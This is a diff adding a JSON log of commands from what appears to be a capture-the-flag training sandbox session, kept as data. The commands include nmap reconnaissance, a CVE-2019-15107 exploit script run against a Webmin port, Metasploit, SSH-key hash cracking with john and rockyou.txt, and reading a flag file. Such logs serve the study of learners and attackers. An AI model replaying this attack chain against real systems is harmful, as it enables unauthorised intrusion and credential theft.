@@ -1,0 +1,416 @@
+{
+ "session_id": "svabensky-Locust_3302_2022-02-18_sandbox-48-0",
+ "user": "",
+ "src_ip": "",
+ "src_port": 0,
+ "started_epoch": 1645193927.902,
+ "mode": "exec",
+ "commands": [
+  {
+   "index": 0,
+   "text": "arp -a",
+   "t_start": 0.0,
+   "t_enter": 0.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 1,
+   "text": "nmap -sP 172.18.1.5",
+   "t_start": 217.38199996948242,
+   "t_enter": 217.38199996948242,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 2,
+   "text": "nmap -sT -O 172.18.1.5",
+   "t_start": 272.3420000076294,
+   "t_enter": 272.3420000076294,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 3,
+   "text": "nmap -sT 172.18.1.5",
+   "t_start": 284.11300015449524,
+   "t_enter": 284.11300015449524,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 4,
+   "text": "nmap -sT 172.18.1.5/22",
+   "t_start": 371.6119999885559,
+   "t_enter": 371.6119999885559,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 5,
+   "text": "nmap -sT 172.18.1.5/10000",
+   "t_start": 391.6579999923706,
+   "t_enter": 391.6579999923706,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 6,
+   "text": "nmap -sT 172.18.1.5/32",
+   "t_start": 401.25100016593933,
+   "t_enter": 401.25100016593933,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 7,
+   "text": "nmap -sn 172.18.1.5/32",
+   "t_start": 447.3270001411438,
+   "t_enter": 447.3270001411438,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 8,
+   "text": "nmap -sT 172.18.1.5/32",
+   "t_start": 454.5659999847412,
+   "t_enter": 454.5659999847412,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 9,
+   "text": "clear",
+   "t_start": 462.5840001106262,
+   "t_enter": 462.5840001106262,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 10,
+   "text": "arp -a",
+   "t_start": 480.49399995803833,
+   "t_enter": 480.49399995803833,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 11,
+   "text": "nmap -sT 192.168.130.237",
+   "t_start": 495.81500005722046,
+   "t_enter": 495.81500005722046,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 12,
+   "text": "nmap -Pn 192.168.130.237",
+   "t_start": 548.4679999351501,
+   "t_enter": 548.4679999351501,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 13,
+   "text": "nmap -sV 178.18.1.5",
+   "t_start": 587.8029999732971,
+   "t_enter": 587.8029999732971,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 14,
+   "text": "nmap -sV 172.18.1.5",
+   "t_start": 633.8819999694824,
+   "t_enter": 633.8819999694824,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 15,
+   "text": "sh CVE-2019-15107.sh",
+   "t_start": 1381.7750000953674,
+   "t_enter": 1381.7750000953674,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 16,
+   "text": "sh CVE-2019-15107.sh 172.18.1.5:10000",
+   "t_start": 1399.930999994278,
+   "t_enter": 1399.930999994278,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 17,
+   "text": "msf",
+   "t_start": 1435.0590000152588,
+   "t_enter": 1435.0590000152588,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 18,
+   "text": "msfconsole",
+   "t_start": 1880.7490000724792,
+   "t_enter": 1880.7490000724792,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 19,
+   "text": "msfconsole",
+   "t_start": 3017.0360000133514,
+   "t_enter": 3017.0360000133514,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 20,
+   "text": "clear",
+   "t_start": 3019.100000143051,
+   "t_enter": 3019.100000143051,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 21,
+   "text": "arp -a",
+   "t_start": 3025.005000114441,
+   "t_enter": 3025.005000114441,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 22,
+   "text": "nmap -sT 172.18.1.5",
+   "t_start": 3035.140000104904,
+   "t_enter": 3035.140000104904,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 23,
+   "text": "nmap -sT 192.168.128.1",
+   "t_start": 3057.3970000743866,
+   "t_enter": 3057.3970000743866,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 24,
+   "text": "nmap -sT 172.18.1.1",
+   "t_start": 3075.223000049591,
+   "t_enter": 3075.223000049591,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 25,
+   "text": "nmap -sT 10.1.0.1",
+   "t_start": 3092.7960000038147,
+   "t_enter": 3092.7960000038147,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 26,
+   "text": "ls",
+   "t_start": 3854.9880001544952,
+   "t_enter": 3854.9880001544952,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 27,
+   "text": "nano haha.txt",
+   "t_start": 3951.138999938965,
+   "t_enter": 3951.138999938965,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 28,
+   "text": "cat haha.txt",
+   "t_start": 3957.4430000782013,
+   "t_enter": 3957.4430000782013,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 29,
+   "text": "python3 ssh2john.py haha.txt > hash",
+   "t_start": 3973.315999984741,
+   "t_enter": 3973.315999984741,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 30,
+   "text": "ls",
+   "t_start": 3975.2569999694824,
+   "t_enter": 3975.2569999694824,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 31,
+   "text": "cat hash",
+   "t_start": 3978.3600001335144,
+   "t_enter": 3978.3600001335144,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 32,
+   "text": "john --wordlist=/usr/share/wordlists/rockyou.txt hash",
+   "t_start": 4012.792999982834,
+   "t_enter": 4012.792999982834,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 33,
+   "text": "ls",
+   "t_start": 4135.296000003815,
+   "t_enter": 4135.296000003815,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 34,
+   "text": "cd /home/kali/.john",
+   "t_start": 4169.009999990463,
+   "t_enter": 4169.009999990463,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 35,
+   "text": "ls -a",
+   "t_start": 4170.920000076294,
+   "t_enter": 4170.920000076294,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 36,
+   "text": "cat john.log",
+   "t_start": 4177.608000040054,
+   "t_enter": 4177.608000040054,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 37,
+   "text": "cat john.pot",
+   "t_start": 4226.140000104904,
+   "t_enter": 4226.140000104904,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 38,
+   "text": "cd ..",
+   "t_start": 4255.28400015831,
+   "t_enter": 4255.28400015831,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 39,
+   "text": "chmod 0600 id_rsa",
+   "t_start": 4320.174999952316,
+   "t_enter": 4320.174999952316,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 40,
+   "text": "chmod 0600 haha.txt",
+   "t_start": 4328.901999950409,
+   "t_enter": 4328.901999950409,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 41,
+   "text": "ls -a",
+   "t_start": 4381.638999938965,
+   "t_enter": 4381.638999938965,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 42,
+   "text": "cd top-secret/",
+   "t_start": 4386.56299996376,
+   "t_enter": 4386.56299996376,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 43,
+   "text": "ls -a",
+   "t_start": 4388.6230001449585,
+   "t_enter": 4388.6230001449585,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 44,
+   "text": "cat flag.txt",
+   "t_start": 4392.463999986649,
+   "t_enter": 4392.463999986649,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  }
+ ],
+ "label": "human"
+}
